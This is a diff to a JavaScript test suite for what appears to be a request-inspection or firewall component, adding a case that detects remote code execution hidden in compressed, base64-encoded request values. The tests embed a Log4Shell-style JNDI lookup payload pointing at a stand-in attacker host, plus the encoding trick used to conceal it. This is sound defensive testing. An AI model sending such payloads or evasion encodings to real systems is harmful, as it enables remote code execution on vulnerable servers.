@@ -168,6 +168,9 @@ describe('remote code execution in request values', () => {
     expect(RCE.ordinary_multipart.filter(inspectForm)).toEqual([]);
     const br = zlib.brotliCompressSync('{"q":"${jndi:ldap://evil.example/a}"}');
     expect(inspect({ body: br, headers: { 'content-encoding': 'br' } })).toMatchObject({ rule: 'rce_jndi_lookup' });
+    // An empty document before the attack, in a value sent as base64.
+    const parts = Buffer.concat(['{}', '${jndi:ldap://evil.example/a}'].map(part => zlib.gzipSync(part)));
+    expect(inspect({ body: { q: parts.toString('base64') }, headers: {} })).toMatchObject({ rule: 'rce_jndi_lookup' });
     expect(inspect({ body: zlib.brotliCompressSync('{"q":"fine"}'), headers: { 'content-encoding': 'br' } })).toBeNull();
     expect(inspect({ body: zlib.brotliCompressSync(Buffer.alloc(1 << 20, 97)), headers: { 'content-encoding': 'br' } }))
       .toMatchObject({ rule: 'payload_inspection_limit', status: 413 });
